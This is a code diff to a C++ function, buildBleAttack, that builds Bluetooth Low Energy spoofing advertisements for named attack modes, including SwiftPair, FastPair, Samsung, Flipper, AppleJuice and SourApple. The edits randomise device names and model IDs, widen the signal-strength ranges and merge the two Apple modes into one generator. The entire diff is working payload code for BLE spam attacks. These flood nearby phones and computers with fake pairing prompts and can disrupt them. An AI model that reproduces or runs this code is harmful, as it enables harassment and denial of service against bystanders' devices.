@@ -135,27 +135,38 @@ size_t buildBleAttack(uint8_t* out,size_t cap,AttackMode mode,const uint8_t e[96
       memcpy(b,data,sizeof(data));b[9]=e[0];b[11]=e[1]%101;n=sizeof(data);break;
     }
     case AttackMode::SwiftPair: {
-      const uint8_t prefix[]={16,0xff,6,0,3,0,0x80};memcpy(b,prefix,sizeof(prefix));
-      char name[11];snprintf(name,sizeof(name),"DD-%02X%02X%02X",e[0],e[1],e[2]);memcpy(b+7,name,9);b[0]=15;n=16;break;
+      const uint8_t prefix[]={0,0xff,6,0,3,0,0x80};memcpy(b,prefix,sizeof(prefix));
+      static const char alphabet[]="abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ";
+      const unsigned length=1+e[0]%10;
+      for(unsigned i=0;i<length;++i)b[7+i]=alphabet[e[1+i]%(sizeof(alphabet)-1)];
+      n=7+length;b[0]=uint8_t(n-1);break;
     }
     case AttackMode::FastPair: {
-      const uint8_t data[]={3,3,0x2c,0xfe,6,0x16,0x2c,0xfe,0,0xb7,0x27,2,0x0a,0};memcpy(b,data,sizeof(data));b[13]=uint8_t(-40+e[0]%21);n=sizeof(data);break;
+      const uint8_t data[]={3,3,0x2c,0xfe,6,0x16,0x2c,0xfe,0,0xb7,0x27,2,0x0a,0};memcpy(b,data,sizeof(data));b[13]=uint8_t(-100+e[0]%120);n=sizeof(data);break;
     }
     case AttackMode::Samsung: {
       const uint8_t data[]={14,0xff,0x75,0,1,0,2,0,1,1,0xff,0,0,0x43,0x1a};memcpy(b,data,sizeof(data));
-      static const uint8_t models[]={0x1a,0x1b,0x1c,0x1d,0x20,0x21};b[14]=models[e[0]%sizeof(models)];n=sizeof(data);break;
+      static const uint8_t models[]={0x1a,0x02,0x03,0x06,0x07,0x08,0x09,0x0b,0x0c,0x11,0x12,0x14,0x16,0x17,0x1c,0x1d,0x20};b[14]=models[e[0]%sizeof(models)];n=sizeof(data);break;
     }
     case AttackMode::Flipper: {
       const uint8_t data[]={2,1,6,6,9,'H','P','L','A','B',3,2,0x81,0x30,2,0x0a,0,9,0xff,0xba,0x0f,0x4c,0x75,0x67,0x26,0xe1,0x80};
-      memcpy(b,data,sizeof(data));for(unsigned i=0;i<5;++i)b[5+i]='A'+e[i]%26;b[12]=0x81+e[5]%3;n=sizeof(data);break;
+      // Keep the complete nine-byte manufacturer field: the upstream length
+      // of five leaves four trailing bytes outside its AD structure.
+      memcpy(b,data,sizeof(data));b[5]='A'+e[0]%26;for(unsigned i=1;i<5;++i)b[5+i]='a'+e[i]%26;b[12]=0x81+e[5]%3;n=sizeof(data);break;
     }
-    case AttackMode::AppleJuice: {
-      const uint8_t data[]={20,0xff,0x4c,0,7,15,0,2,0x20,0xac,0x90,0x85,0x75,0x94,0x65,0,0,0,0,0,0};
-      memcpy(b,data,sizeof(data));static const uint8_t models[]={2,0xf,0x13,0x14,0xe,0xa,0xc,0x11,5,0x10,9,0x17,0x12,0x16};b[7]=models[e[0]%sizeof(models)];memcpy(b+15,e+1,5);n=sizeof(data);break;
-    }
+    case AttackMode::AppleJuice:
     case AttackMode::SourApple: {
-      const uint8_t data[]={10,0xff,0x4c,0,0x0f,5,0xc0,0x27,0,0,0};memcpy(b,data,sizeof(data));
-      static const uint8_t actions[]={0x27,9,2,0x1e,0x2b,0x2f,1,6,0x20};b[7]=actions[e[0]%sizeof(actions)];memcpy(b+8,e+1,3);n=sizeof(data);break;
+      // Both upstream Apple entries share a generator; their schedules differ.
+      // One of ten selector classes uses a device form, the others an action.
+      if(e[0]%10){
+        const uint8_t data[]={10,0xff,0x4c,0,0x0f,5,0xc0,0x27,0,0,0};memcpy(b,data,sizeof(data));
+        static const uint8_t actions[]={0x27,9,2,0x1e,0x2b,0x2f,1,6,0x20};b[7]=actions[e[1]%sizeof(actions)];memcpy(b+8,e+2,3);n=sizeof(data);
+      }else{
+        const uint8_t data[]={20,0xff,0x4c,0,7,15,0,2,0x20,0xac,0x90,0x85,0x75,0x94,0x65,0,0,0,0,0,0};memcpy(b,data,sizeof(data));
+        static const uint16_t models[]={0x0220,0x0f20,0x1320,0x1420,0x0e20,0x0a20,0x0055,0x0c20,0x1120,0x0520,0x1020,0x0920,0x1720,0x1220,0x1620};
+        const uint16_t model=models[e[1]%(sizeof(models)/sizeof(models[0]))];b[7]=model>>8;b[8]=uint8_t(model);memcpy(b+15,e+2,5);n=sizeof(data);
+      }
+      break;
     }
     default:return 0;
   }
